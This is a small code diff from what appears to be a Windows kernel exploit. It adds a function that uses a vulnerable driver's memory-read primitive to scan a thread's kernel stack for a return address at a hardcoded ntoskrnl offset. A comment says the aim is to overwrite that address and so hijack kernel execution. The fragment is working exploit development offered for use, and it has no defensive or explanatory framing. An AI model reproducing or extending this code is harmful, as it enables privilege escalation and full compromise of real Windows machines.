@@ -36,3 +36,22 @@ UINT64 stackbasefinder(VulnerableDriver& driver, UINT64 ethread) {
     driver.Read(&stackbase, ethread + 0x38, 0x8);
     return stackbase;
 }
+
+UINT64 targetretaddress(VulnerableDriver& driver, UINT64 stackbase, UINT64 ntobase) {
+    //this should find the return address of the apcinterrupt call so we can overwrite it on our stack. 
+    UINT64 targetOffset = 0x6aeb1b; //make this dynamic later TODO
+
+    UINT64 targetret = ntobase + targetOffset;
+
+    UINT64 finalval;
+    
+    for (int i = 0x8; i < 0x5000; i += 0x8) {
+        UINT64 stackval;
+        driver.Read(&stackval, stackbase-i, 0x8);
+        if (stackval == targetret) {
+            finalval = stackbase - i;
+            break;
+        }
+    }
+    return finalval;
+}
